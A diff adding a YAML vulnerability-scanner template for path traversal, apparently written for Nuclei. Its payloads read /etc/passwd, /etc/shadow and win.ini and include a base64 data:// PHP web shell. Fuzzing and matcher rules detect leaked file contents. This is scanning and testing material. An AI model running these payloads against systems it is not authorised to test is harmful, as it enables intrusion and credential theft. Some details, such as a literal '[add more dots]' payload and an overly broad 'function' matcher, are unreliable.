@@ -1,0 +1,159 @@
+id: path-traversal-advanced
+
+info:
+  name: Advanced Path Traversal with Encoding Bypasses
+  author: m0erbye
+  severity: high
+  description: |
+    Detects path traversal vulnerabilities using advanced bypass techniques including
+    unicode encoding, double encoding, null bytes, and various obfuscation methods.
+  reference:
+    - https://owasp.org/www-community/attacks/Path_Traversal
+    - https://portswigger.net/web-security/file-path-traversal
+  tags: lfi,traversal,path-traversal,file-inclusion
+  metadata:
+    max-request: 40
+
+http:
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET"'
+
+    payloads:
+      traversal:
+        # Classic traversal
+        - '../../../etc/passwd'
+        - '..\\..\\..\\windows\\win.ini'
+        # URL encoded
+        - '..%2F..%2F..%2Fetc%2Fpasswd'
+        - '..%5c..%5c..%5cwindows%5cwin.ini'
+        # Double URL encoded
+        - '..%252F..%252F..%252Fetc%252Fpasswd'
+        # Unicode encoding
+        - '..%c0%af..%c0%af..%c0%afetc%c0%afpasswd'
+        - '..%c1%9c..%c1%9c..%c1%9cetc%c1%9cpasswd'
+        # UTF-8 encoding
+        - '..%e0%80%af..%e0%80%af..%e0%80%afetc%e0%80%afpasswd'
+        # Null byte injection (PHP < 5.3)
+        - '../../../etc/passwd%00'
+        - '../../../etc/passwd%00.jpg'
+        # Absolute paths
+        - '/etc/passwd'
+        - '/etc/shadow'
+        - 'C:\\windows\\win.ini'
+        - 'C:\\boot.ini'
+        # Dot truncation
+        - '../../../etc/passwd............[add more dots]............'
+        # UNC paths
+        - '\\\\localhost\\c$\\windows\\win.ini'
+        # Path normalization bypass
+        - '....//....//....//etc/passwd'
+        - '..../..../..../etc/passwd'
+        - '....\\\\....\\\\....\\\\windows\\\\win.ini'
+        # Mixed encoding
+        - '..%2F..%2F..%2F..%5Cetc%5Cpasswd'
+        - '%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd'
+        # With file:// protocol
+        - 'file:///etc/passwd'
+        - 'file://C:/windows/win.ini'
+        # PHP filter wrappers
+        - 'php://filter/convert.base64-encode/resource=../../../../etc/passwd'
+        - 'php://filter/read=string.rot13/resource=../../../../etc/passwd'
+        # Zip wrapper
+        - 'zip://uploads/file.zip%23shell.php'
+        # Data wrapper
+        - 'data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4='
+
+    fuzzing:
+      - part: query
+        mode: single
+        keys:
+          - file
+          - path
+          - page
+          - include
+          - template
+          - document
+          - folder
+          - root
+          - dir
+          - pg
+          - load
+          - read
+          - view
+          - download
+          - filename
+          - filepath
+          - url
+          - resource
+        fuzz:
+          - "{{traversal}}"
+
+      - part: query
+        mode: single
+        keys-regex:
+          - '.*file.*'
+          - '.*path.*'
+          - '.*page.*'
+          - '.*dir.*'
+        fuzz:
+          - "{{traversal}}"
+
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      - type: regex
+        name: unix_passwd
+        part: body
+        regex:
+          - 'root:.*?:[0-9]*:[0-9]*:'
+          - 'daemon:.*?:[0-9]*:[0-9]*:'
+          - 'bin:.*?:[0-9]*:[0-9]*:'
+        condition: or
+
+      - type: word
+        name: unix_files
+        part: body
+        words:
+          - '/bin/bash'
+          - '/bin/sh'
+          - '/sbin/nologin'
+          - 'nologin'
+        condition: or
+
+      - type: word
+        name: windows_files
+        part: body
+        words:
+          - '[boot loader]'
+          - '[operating systems]'
+          - '[extensions]'
+          - 'for 16-bit app support'
+          - '[fonts]'
+          - '[Mail]'
+        condition: or
+
+      - type: regex
+        name: base64_encoded
+        part: body
+        regex:
+          - 'cm9vdDo.*?Ogo.*?Ogo'  # base64 for "root:*:0:0"
+
+      - type: word
+        name: php_source
+        part: body
+        words:
+          - '<?php'
+          - '<?='
+          - 'function'
+        condition: or
+
+    extractors:
+      - type: regex
+        part: body
+        group: 1
+        regex:
+          - '(root:.*?:[0-9]*:[0-9]*:.*)'
+          - '(\[boot loader\][\s\S]{0,200})'
